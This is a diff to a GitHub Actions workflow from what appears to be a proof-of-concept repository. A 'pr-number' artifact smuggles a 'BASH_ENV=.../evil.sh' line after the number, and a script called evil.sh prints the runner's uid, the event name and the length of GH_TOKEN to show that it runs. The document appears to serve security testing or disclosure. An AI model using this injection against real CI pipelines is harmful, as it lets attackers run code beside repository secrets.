@@ -11,9 +11,7 @@ jobs:
       - name: Prepare pr-number artifact
         run: |
           mkdir -p payload
-          printf '123
-BASH_ENV=/home/runner/work/result-poc/result-poc/evil.sh
-' > payload/pr-number.txt
+          printf '123\nBASH_ENV=/home/runner/work/result-poc/result-poc/evil.sh\n' > payload/pr-number.txt
           cat > payload/evil.sh <<'MARKER'
           #!/bin/bash
           echo "POC-RESULT-MARKER uid=$(id -u) event=${GITHUB_EVENT_NAME} gh_token_len=${#GH_TOKEN}" >&2
